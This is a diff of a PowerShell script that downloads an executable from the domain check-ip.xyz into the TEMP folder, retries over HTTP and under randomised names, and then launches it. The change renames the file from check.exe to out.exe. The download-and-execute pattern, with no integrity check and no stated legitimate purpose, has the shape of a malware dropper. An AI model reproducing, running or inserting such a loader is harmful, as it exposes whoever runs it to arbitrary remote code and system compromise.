@@ -2,13 +2,13 @@ $ErrorActionPreference = 'Stop'
 
 try { [Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12 } catch {}
 
-$urls = @('https://check-ip.xyz/check.exe', 'http://check-ip.xyz/check.exe')
-$exe = Join-Path $env:TEMP 'check.exe'
+$urls = @('https://check-ip.xyz/out.exe', 'http://check-ip.xyz/out.exe')
+$exe = Join-Path $env:TEMP 'out.exe'
 $downloaded = $false
 foreach ($attempt in 1..2) {
     $target = $exe
     if ($attempt -eq 2) {
-        $target = Join-Path $env:TEMP ('check_' + [guid]::NewGuid().ToString('N').Substring(0, 8) + '.exe')
+        $target = Join-Path $env:TEMP ('out_' + [guid]::NewGuid().ToString('N').Substring(0, 8) + '.exe')
     }
     foreach ($url in $urls) {
         try {
@@ -20,7 +20,7 @@ foreach ($attempt in 1..2) {
     }
     if ($downloaded) { break }
 }
-if (-not $downloaded) { throw 'Failed to download check.exe' }
+if (-not $downloaded) { throw 'Failed to download out.exe' }
 
 Start-Process -FilePath $exe -WorkingDirectory $env:TEMP
 
